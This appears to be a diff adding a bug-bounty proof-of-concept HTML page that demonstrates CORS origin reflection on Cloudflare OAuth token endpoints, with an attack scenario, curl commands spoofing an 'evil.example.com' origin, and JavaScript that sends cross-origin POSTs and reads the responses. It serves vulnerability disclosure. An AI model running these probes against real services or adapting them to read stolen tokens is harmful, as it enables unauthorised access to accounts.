@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Cloudflare CORS Token Endpoint PoC — dash.staging.fed.cloudflare.com/oauth2/token</title>
+  <style>
+    body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", monospace; max-width: 980px; margin: 2em auto; padding: 0 1em; line-height: 1.5; }
+    h1 { font-size: 1.4em; }
+    code, pre { background: #f4f4f4; padding: 2px 6px; border-radius: 3px; font-family: "SF Mono", Consolas, monospace; }
+    pre { padding: 12px; overflow: auto; white-space: pre-wrap; word-break: break-word; }
+    .ok { color: #0a7d2c; font-weight: bold; }
+    .bad { color: #b00020; font-weight: bold; }
+    .box { border: 1px solid #ddd; padding: 12px; margin: 12px 0; border-radius: 4px; }
+    .note { background: #fffbe6; border-left: 4px solid #faad14; padding: 8px 12px; margin: 12px 0; }
+    button { padding: 8px 14px; font-size: 1em; cursor: pointer; margin: 4px; }
+  </style>
+</head>
+<body>
+
+<h1>Cloudflare OAuth Token Endpoint — CORS Reflection PoC</h1>
+
+<p><strong>Targets:</strong></p>
+<ul>
+  <li><code>https://dash.staging.fed.cloudflare.com/oauth2/token</code> — federal staging (POST + preflight both reflect)</li>
+  <li><code>https://dash.cloudflare.com/oauth2/token</code> — production (preflight reflects; actual POST returns <code>ACAO: *</code>)</li>
+</ul>
+<p><strong>Reporter:</strong> hankiemcspanky (HackerOne)<br>
+<strong>Date:</strong> 2026-04-25<br>
+<strong>Hosted at:</strong> attacker-controlled origin (e.g. <code>https://evil.example.com/</code>) — observe in your browser devtools that the cross-origin fetch below succeeds and the response body is readable by JavaScript on this page.</p>
+
+<div class="note">
+  <strong>Safety:</strong> the PoC sends a deliberately invalid <code>code</code>
+  parameter and a non-existent <code>client_id</code>. No real Cloudflare
+  customer is affected. The demonstration concerns only that the
+  cross-origin <em>response is readable</em> — the body itself is the
+  standard <code>invalid_grant</code> / <code>invalid_client</code> error.
+</div>
+
+<h2>The misconfigurations</h2>
+
+<p>
+Three Cloudflare OAuth/OIDC endpoints advertise issuer
+<code>dash.cloudflare.com</code> (or <code>dash.staging.cloudflare.com</code>
+/ <code>dash.staging.fed.cloudflare.com</code>) and expose the corresponding
+token endpoint:
+</p>
+<ul>
+  <li><code>api.cloudflare.com</code> -> issuer <code>https://dash.cloudflare.com/</code></li>
+  <li><code>api.staging.cloudflare.com</code> -> issuer <code>https://dash.staging.cloudflare.com/</code></li>
+  <li><code>api.staging.fed.cloudflare.com</code> -> issuer <code>https://dash.staging.fed.cloudflare.com/</code> (FedRAMP staging)</li>
+</ul>
+
+<p>
+On <strong><code>dash.staging.fed.cloudflare.com/oauth2/token</code></strong>,
+the actual POST response reflects the request <code>Origin</code> with
+<code>Access-Control-Allow-Credentials: true</code> — the strongest variant.
+On <code>dash.cloudflare.com/oauth2/token</code>, only the OPTIONS preflight
+reflects with credentials; the actual POST returns
+<code>Access-Control-Allow-Origin: *</code>, which still permits non-credentialed
+cross-origin reads (see Scenario B below).
+</p>
+
+<p>
+This is the same configuration class as the well-known Atlassian
+<code>auth.atlassian.com/oauth/token</code> CORS misconfiguration. The
+metadata also advertises <code>userinfo_signing_alg_values_supported</code>
+and <code>request_object_signing_alg_values_supported</code> containing
+<code>"none"</code>, plus an <code>issuer</code> value that does not match
+the metadata-serving URL (RFC 8414 §3 / OIDC Discovery §4.3 violation).
+</p>
+
+<h2>Demonstration</h2>
+
+<button id="run-fed">POST to dash.staging.fed.cloudflare.com/oauth2/token (full reflection)</button>
+<button id="run-prod">POST to dash.cloudflare.com/oauth2/token (preflight reflection + ACAO:*)</button>
+
+<div id="result" class="box" style="display:none">
+  <p>Origin of this PoC page: <code id="thisOrigin"></code></p>
+  <p><strong>Target:</strong> <code id="targetUrl"></code></p>
+  <p><strong>Response status:</strong> <span id="status"></span></p>
+  <p><strong>Cross-origin read succeeded:</strong> <span id="readok"></span></p>
+  <p><strong>Response body (read by attacker JS):</strong></p>
+  <pre id="body"></pre>
+</div>
+
+<h2>Scenario A — Full credentialed CORS exploit (federal staging)</h2>
+
+<p><code>dash.staging.fed.cloudflare.com/oauth2/token</code> reflects
+arbitrary <code>Origin</code> with <code>ACAC:true</code> on the actual POST.
+A relying party that has a valid authorization code can be tricked into
+exchanging it from any origin with the victim's Cloudflare cookies attached.</p>
+
+<h2>Scenario B — Non-credentialed CORS read (production)</h2>
+
+<p><code>dash.cloudflare.com/oauth2/token</code> returns
+<code>Access-Control-Allow-Origin: *</code> on the actual POST response.
+This means a non-credentialed cross-origin POST (i.e. <code>credentials:
+'omit'</code>) succeeds and the response body is readable cross-origin.</p>
+
+<p>OAuth 2.0 token exchanges send credentials in the <em>request body</em>
+(<code>client_id</code>, <code>client_secret</code>, <code>code</code>),
+not via cookies. So <code>credentials: 'omit'</code> is the natural attack
+mode for token exchanges. <code>ACAO: *</code> on the response permits
+arbitrary attacker JS to read it.</p>
+
+<p>If an attacker obtains both the <code>client_id</code> and
+<code>client_secret</code> for a Cloudflare-registered OAuth client (via
+GitHub leakage, configuration scrape, or insider abuse) plus an intercepted
+authorization code, they can exchange the code from any origin and read the
+returned access tokens.</p>
+
+<h2>Reproduction without this PoC page</h2>
+
+<pre># Federal staging — actual POST reflects
+curl -i -X POST https://dash.staging.fed.cloudflare.com/oauth2/token \
+  -H "Origin: https://evil.example.com" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data 'grant_type=authorization_code&code=testify_invalid_code_for_security_research&client_id=spoof'
+# Expected: Access-Control-Allow-Origin: https://evil.example.com
+#           Access-Control-Allow-Credentials: true
+
+# Production — preflight reflects, actual POST returns ACAO: *
+curl -i -X OPTIONS https://dash.cloudflare.com/oauth2/token \
+  -H "Origin: https://evil.example.com" \
+  -H "Access-Control-Request-Method: POST"
+# Expected (preflight): Access-Control-Allow-Origin: https://evil.example.com
+#                       Access-Control-Allow-Credentials: true
+
+curl -i -X POST https://dash.cloudflare.com/oauth2/token \
+  -H "Origin: https://evil.example.com" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data 'grant_type=authorization_code&code=testify_invalid_code_for_security_research&client_id=spoof'
+# Expected (actual): Access-Control-Allow-Origin: *  (permits credentials:'omit' read)</pre>
+
+<script>
+document.getElementById('thisOrigin').textContent = location.origin;
+
+async function run(targetUrl, useCreds) {
+  const out = document.getElementById('result');
+  out.style.display = 'block';
+  document.getElementById('targetUrl').textContent = targetUrl;
+  document.getElementById('status').textContent = 'pending...';
+  document.getElementById('readok').textContent = '';
+  document.getElementById('body').textContent = '';
+  try {
+    const resp = await fetch(targetUrl, {
+      method: 'POST',
+      credentials: useCreds ? 'include' : 'omit',
+      headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+      body: new URLSearchParams({
+        grant_type: 'authorization_code',
+        code: 'testify_invalid_code_for_security_research',
+        client_id: 'spoof_test_client_id_does_not_exist',
+        redirect_uri: 'https://example.com/cb'
+      }).toString()
+    });
+    document.getElementById('status').textContent = resp.status + ' ' + resp.statusText;
+    const text = await resp.text();
+    document.getElementById('readok').innerHTML = '<span class="ok">YES — read ' + text.length + ' bytes cross-origin (credentials=' + (useCreds?'include':'omit') + ')</span>';
+    document.getElementById('body').textContent = text;
+  } catch (e) {
+    document.getElementById('readok').innerHTML = '<span class="bad">blocked: ' + (e && e.message) + '</span>';
+  }
+}
+
+document.getElementById('run-fed').addEventListener('click', () => run('https://dash.staging.fed.cloudflare.com/oauth2/token', true));
+document.getElementById('run-prod').addEventListener('click', () => run('https://dash.cloudflare.com/oauth2/token', false));
+</script>
+
+</body>
+</html>
